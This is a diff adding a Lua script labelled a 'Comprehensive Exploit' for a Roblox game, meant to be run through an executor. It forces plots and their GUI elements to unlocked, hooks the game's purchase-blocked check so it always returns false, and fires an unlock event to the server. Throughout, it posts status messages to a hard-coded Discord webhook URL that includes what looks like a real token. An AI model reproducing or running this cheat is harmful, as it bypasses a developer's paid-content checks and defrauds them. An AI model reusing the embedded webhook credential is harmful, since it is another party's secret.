@@ -1,0 +1,109 @@
+-- Comprehensive Exploit to Bypass Locks and Unlock Content in Roblox Game  
+-- Requires execution within the Roblox client context (e.g., using Executor)
+
+local Players = game:GetService("Players")  
+local LocalPlayer = game:GetService("Players").LocalPlayer  
+local ReplicatedStorage = game:GetService("ReplicatedStorage")  
+local Workspace = game:GetService("Workspace")  
+local HttpService = game:GetService("HttpService")  
+local DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1449052716348211326/gLnHYyMI16YD7EwzwXuG3PKnP4qIEFZ7pxWX47ngkqTGeKXno1fuYOE03o2HvfVeFzjg" -- Replace with your webhook
+
+-- Function to send data to ||Discord||  
+local function SendToDiscord(message)  
+    local data = {  
+        content = message  
+    }  
+    local jsonData = HttpService:JSONEncode(data)  
+    HttpService:PostAsync(DISCORD_WEBHOOK_URL, jsonData)  
+end
+
+-- Find the PlotClient module  
+local PlotClient = ReplicatedStorage:WaitForChild("Classes"):WaitForChild("PlotClient")
+
+-- Find the Signal module  
+local Signal = ReplicatedStorage:WaitForChild("Packages"):WaitForChild("Signal")
+
+-- Find the Plots folder  
+local Plots = Workspace:FindFirstChild("Plots")
+
+-- Function to force unlock a plot  
+local function ForceUnlockPlot(plotModel)  
+    if plotModel and plotModel:IsA("Model") then  
+        -- Attempt to modify the BillboardGui's Locked property  
+        local billboardGui = plotModel:FindFirstChild("BillboardGui")  
+        if billboardGui then  
+            local success, errorMessage = pcall(function()  
+                billboardGui.Locked = false  
+            end)  
+            if success then  
+                SendToDiscord("BillboardGui unlocked for: " .. plotModel.Name)  
+                print("BillboardGui unlocked for:", plotModel.Name)  
+            else  
+                warn("Failed to unlock BillboardGui for:", plotModel.Name, errorMessage)  
+                SendToDiscord("Failed to unlock BillboardGui for: " .. plotModel.Name .. ". Error: " .. errorMessage)  
+            end  
+        end
+
+        -- Attempt to modify the Model's Locked property  
+        if plotModel:FindFirstChild("Locked") then  
+            local success, errorMessage = pcall(function()  
+                plotModel.Locked = false  
+            end)  
+            if success then  
+                SendToDiscord("Model unlocked for: " .. plotModel.Name)  
+                print("Model unlocked for:", plotModel.Name)  
+            else  
+                warn("Failed to unlock Model for:", plotModel.Name, errorMessage)  
+                SendToDiscord("Failed to unlock Model for: " .. plotModel.Name .. ". Error: " .. errorMessage)  
+            end  
+        end  
+    else  
+        warn("Invalid plot model provided.")  
+        SendToDiscord("Invalid plot model provided.")  
+    end  
+end
+
+-- Hook into the UpdatePurchaseBlockedLabel function  
+if PlotClient and PlotClient.UpdatePurchaseBlockedLabel then  
+    local originalUpdatePurchaseBlockedLabel = PlotClient.UpdatePurchaseBlockedLabel  
+    PlotClient.UpdatePurchaseBlockedLabel = function(plotId, blocked)  
+        -- Always return false (unblocked)  
+        SendToDiscord("Hooked UpdatePurchaseBlockedLabel. Always returning false.")  
+        print("Hooked UpdatePurchaseBlockedLabel. Always returning false.")  
+        return false  
+    end  
+    print("UpdatePurchaseBlockedLabel hooked.")  
+end
+
+-- Attempt to fire the UnlockEvent  
+if Signal and Signal:FindFirstChild("UnlockEvent") then  
+    local UnlockEvent = Signal:FindFirstChild("UnlockEvent")  
+    local success, errorMessage = pcall(function()  
+        UnlockEvent:FireServer()  
+    end)  
+    if success then  
+        SendToDiscord("UnlockEvent fired successfully.")  
+        print("Unlock Event Fired.")  
+    else  
+        warn("Failed to fire UnlockEvent:", errorMessage)  
+        SendToDiscord("Failed to fire UnlockEvent. Error: " .. errorMessage)  
+    end  
+else  
+    warn("UnlockEvent not found in Signal.")  
+    SendToDiscord("UnlockEvent not found in Signal.")  
+end
+
+-- Main execution  
+if Plots then  
+    for i, plotModel in ipairs(Plots:GetChildren()) do  
+        if plotModel:IsA("Model") then  
+            ForceUnlockPlot(plotModel)  
+        end  
+    end  
+else  
+    warn("Plots folder not found in Workspace.")  
+    SendToDiscord("Plots folder not found in Workspace.")  
+end
+
+SendToDiscord("Exploit execution completed.")  
+print("Exploit execution completed.")
